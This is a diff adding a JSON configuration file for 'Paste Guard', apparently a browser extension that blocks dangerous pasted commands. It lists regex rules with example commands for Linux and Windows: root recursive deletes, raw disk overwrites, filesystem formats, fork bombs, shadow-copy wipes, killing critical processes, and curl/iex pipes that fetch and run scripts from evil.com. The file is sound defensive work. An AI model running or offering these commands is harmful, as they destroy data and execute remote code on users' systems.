@@ -1,0 +1,144 @@
+{
+  "_instructions": {
+    "overview": "Configuration file for Paste Guard. Only the 'rules' array is parsed by the extension; keys starting with '_' are ignored.",
+    "escaping_rules": {
+      "double_backslashes": "Standard JSON requires escaping backslashes. Always write '\\\\s' instead of '\\s' for whitespace, '\\\\.' instead of '\\.' for literal dots, and '\\\\\\\\' for a literal Windows backslash.",
+      "quotes": "If a regex needs a double quote, escape it as '\\\"'."
+    },
+    "flags_reference": {
+      "i": "Case-insensitive (matches 'FORMAT C:', 'Format c:', 'format c:').",
+      "m": "Multiline mode (makes '^' and '$' match the start/end of EACH line rather than the entire pasted text block—essential for multi-line scripts).",
+      "im": "Combines both case-insensitive and multiline matching.",
+      "empty": "Use \"\" for case-sensitive, single-string matching (e.g., symbols like fork bombs)."
+    },
+    "fields": {
+      "os": "'linux' or 'windows' (used for UI filtering and alert messages).",
+      "target": "Human-readable name shown to the user when a paste is blocked.",
+      "flags": "JavaScript RegExp flags ('i', 'm', 'im', or '').",
+      "pattern": "JSON-escaped regular expression string.",
+      "catches": "Array of example commands this rule blocks (serves as documentation and self-test cases)."
+    }
+  },
+  "version": "1.1.1",
+  "rules": [
+    {
+      "os": "linux",
+      "target": "Root Recursive Delete",
+      "flags": "i",
+      "pattern": "rm\\s+-[a-zA-Z]*[rf][a-zA-Z]*\\s+(/|/\\*|--no-preserve-root)",
+      "catches": ["rm -rf /", "rm -fr /*", "rm -rf --no-preserve-root /"]
+    },
+    {
+      "os": "linux",
+      "target": "Raw Disk Overwrite (dd)",
+      "flags": "i",
+      "pattern": "(dd\\s+.*of=|>\\s*)/dev/(sd|nvme|hd|vd|mmcblk)",
+      "catches": ["dd if=/dev/zero of=/dev/sda", "cat /dev/urandom > /dev/nvme0n1"]
+    },
+    {
+      "os": "linux",
+      "target": "Filesystem Format",
+      "flags": "i",
+      "pattern": "mkfs(\\.[a-z0-9]+)?\\s+(-t\\s+[a-z0-9]+\\s+)?/dev/",
+      "catches": ["mkfs.ext4 /dev/sda1", "mkfs -t xfs /dev/nvme0n1p1"]
+    },
+    {
+      "os": "linux",
+      "target": "Partition Table Wipe",
+      "flags": "i",
+      "pattern": "(wipefs\\s+-a|sgdisk\\s+--zap-all)\\s+/dev/",
+      "catches": ["wipefs -a /dev/sda", "sgdisk --zap-all /dev/nvme0n1"]
+    },
+    {
+      "os": "linux",
+      "target": "Bash Fork Bomb",
+      "flags": "",
+      "pattern": ":\\(\\)\\s*\\{\\s*:\\s*\\|\\s*:\\s*&\\s*\\}\\s*;",
+      "catches": [":(){ :|:& };:", ":() { : | : & } ; :"]
+    },
+    {
+      "os": "linux",
+      "target": "Global Permission Reset",
+      "flags": "i",
+      "pattern": "(chmod|chown)\\s+-R\\s+(000|777|nobody(?::[^\\s]+)?)\\s+/",
+      "catches": ["chmod -R 000 /", "chmod -R 777 /", "chown -R nobody:nobody /"]
+    },
+    {
+      "os": "linux",
+      "target": "Kernel SysRq Trigger",
+      "flags": "i",
+      "pattern": "echo\\s+[cb]\\s*>\\s*/proc/sysrq-trigger",
+      "catches": ["echo c > /proc/sysrq-trigger", "echo b > /proc/sysrq-trigger"]
+    },
+    {
+      "os": "linux",
+      "target": "Remote Script Pipe",
+      "flags": "i",
+      "pattern": "(curl|wget)\\s+.*\\|\\s*(ba)?sh",
+      "catches": ["curl -s http://evil.com/x.sh | bash", "wget -O - http://evil.com/x | sh"]
+    },
+    {
+      "os": "windows",
+      "target": "Drive Format",
+      "flags": "i",
+      "pattern": "format\\s+[a-zA-Z]:",
+      "catches": ["format c:", "FORMAT D: /fs:NTFS /q /y"]
+    },
+    {
+      "os": "windows",
+      "target": "System Folder Wipe",
+      "flags": "i",
+      "pattern": "(rd|rmdir|del|erase)\\s+.*([a-zA-Z]:\\\\(\\*|Windows|System32)?)",
+      "catches": ["rd /s /q C:\\", "del /f /s /q C:\\*.*", "rmdir /s /q C:\\Windows\\System32"]
+    },
+    {
+      "os": "windows",
+      "target": "DiskPart Clean",
+      "flags": "im",
+      "pattern": "^\\s*clean(\\s+all)?\\s*$",
+      "catches": ["clean", "clean all", "select disk 0\nclean"]
+    },
+    {
+      "os": "windows",
+      "target": "Registry Hive Delete",
+      "flags": "i",
+      "pattern": "reg\\s+delete\\s+HKLM\\\\(SYSTEM|SOFTWARE)",
+      "catches": ["reg delete HKLM\\SYSTEM /f", "reg delete HKLM\\SOFTWARE /f"]
+    },
+    {
+      "os": "windows",
+      "target": "Bootloader Delete",
+      "flags": "i",
+      "pattern": "bcdedit\\s+/delete",
+      "catches": ["bcdedit /delete {current}", "bcdedit /delete {bootmgr} /f"]
+    },
+    {
+      "os": "windows",
+      "target": "Shadow Copy Wipe",
+      "flags": "i",
+      "pattern": "vssadmin\\s+delete\\s+shadows",
+      "catches": ["vssadmin delete shadows /all /quiet"]
+    },
+    {
+      "os": "windows",
+      "target": "Batch Fork Bomb",
+      "flags": "i",
+      "pattern": "%0\\s*\\|\\s*%0",
+      "catches": ["%0|%0", "%0 | %0"]
+    },
+    {
+      "os": "windows",
+      "target": "Critical Process Kill",
+      "flags": "i",
+      "pattern": "taskkill\\s+/f\\s+/im\\s+(svchost|csrss|lsass|wininit)\\.exe",
+      "catches": ["taskkill /f /im svchost.exe", "taskkill /f /im lsass.exe"]
+    },
+    {
+      "os": "windows",
+      "target": "PowerShell Wipe/RCE",
+      "flags": "i",
+      "pattern": "(Remove-Item|Clear-Disk|Format-Volume|Invoke-Expression|iex\\s*\\()",
+      "catches": ["Remove-Item -Path C:\\ -Recurse -Force", "Clear-Disk -Number 0 -RemoveData", "iex (irm http://evil.com)"]
+    }
+  ]
+}
